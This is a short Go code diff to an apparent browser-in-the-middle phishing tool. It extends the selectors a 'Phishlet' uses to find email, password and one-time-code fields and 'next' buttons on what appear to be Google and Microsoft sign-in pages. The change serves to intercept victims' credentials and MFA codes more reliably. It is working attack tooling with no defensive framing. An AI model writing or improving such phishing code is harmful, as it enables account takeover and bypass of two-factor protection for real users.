@@ -1194,9 +1194,13 @@ func (p *Phishlet) BitmSelectors(step string) []string {
 	case "user":
 		return []string{"#identifierId", "input[type=email]"}
 	case "next":
-		return []string{"#identifierNext", "#passwordNext"}
+		return []string{"#identifierNext", "#passwordNext", "#totpNext", "#idSIButton9"}
 	case "otp":
-		return []string{"input[name=otp]", "input[type=tel][maxlength='6']"}
+		return []string{
+			"input[name=otp]", "#totpPin", "input[name=totpPin]", "input[name=otc]",
+			"input[name=Pin]", "input[autocomplete=one-time-code]", "input[type=tel][maxlength='6']",
+			"input[type=tel]", "input[inputmode=numeric]",
+		}
 	}
 	return nil
 }
